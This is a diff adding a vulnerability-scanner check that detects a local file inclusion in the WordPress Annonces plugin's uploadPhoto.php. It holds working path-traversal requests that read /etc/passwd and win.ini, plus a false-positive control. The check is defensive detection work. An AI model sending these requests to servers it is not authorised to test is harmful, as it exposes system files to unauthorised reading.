@@ -1,0 +1,110 @@
+# WordPress Annonces plugin: local file inclusion in uploadPhoto.php (mainPluginFile / abspath)
+#
+# includes/lib/photo/uploadPhoto.php of the Annonces plugin builds an include path from the mainPluginFile and abspath
+# parameters without checking them, so it includes and prints a local file.
+#
+# Detection (read-only, QoD 75): per install folder (web root, /wordpress, /wp, /blog), GET
+# wp-content/plugins/annonces/includes/lib/photo/uploadPhoto.php?mainPluginFile=/etc/passwd&abspath=../../../../../../
+# (and the same with windows/win.ini) must return a system file signature ("root:…:0:0", "[fonts]"). The request goes
+# out as a raw HTTP/1.0 request so the "../" sequence is sent as written. Control: the same request for a random
+# non-existent file must be answered over HTTP and must not return the signature (rules out servers that print the same
+# text for every request).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_49689.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control.
+uid: e7a03c58-1d94-4b62-8f15-a4c92d6b3e07
+name: "WordPress Annonces plugin uploadPhoto.php local file inclusion"
+description: |
+  Detects the local file inclusion in includes/lib/photo/uploadPhoto.php of the WordPress Annonces plugin, where the
+  mainPluginFile and abspath parameters are used to build the name of an included file without being checked.
+
+  Under the web root, /wordpress, /wp and /blog, the check requests the script with a mainPluginFile that points to
+  /etc/passwd, then to windows/win.ini, and looks for the signature of the file in the reply. The same request for a
+  random file that does not exist must be answered and must not return the signature. The read is limited to
+  world-readable files, nothing is written to the target and the file content is not stored.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, annonces, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ name: "noctis" + rand_hex(6) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/annonces/includes/lib/photo/uploadPhoto.php?mainPluginFile=/etc/passwd&abspath=../../../../../../ HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/annonces/includes/lib/photo/uploadPhoto.php?mainPluginFile=/windows/win.ini&abspath=../../../../../../ HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/annonces/includes/lib/photo/uploadPhoto.php?mainPluginFile=/tmp/{{q.name}}&abspath=../../../../../../ HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "pw.connected || wi.connected"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let sig = |s| ereg("root:.*:0:0:", s) || ereg("(?i)\\[fonts\\]", s);
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      ctl.connected && ereg("^HTTP/1\\.[01] ", c) && (sig.call(p) || sig.call(w)) && !sig.call(c)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "WordPress Annonces plugin uploadPhoto.php local file inclusion"
+        description: "Under {{dir}} on port {{port}}, the mainPluginFile parameter of the Annonces plugin uploadPhoto.php included a system file (its signature came back), while a file that does not exist did not: anyone can read local files of the web server with it."
+        remediation: "Remove or update the Annonces plugin to a release that validates mainPluginFile and abspath."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/annonces/includes/lib/photo/uploadPhoto.php?mainPluginFile=/etc/passwd&abspath=../… returned a system file signature on port {{port}}; a random file did not"
+      stop: true
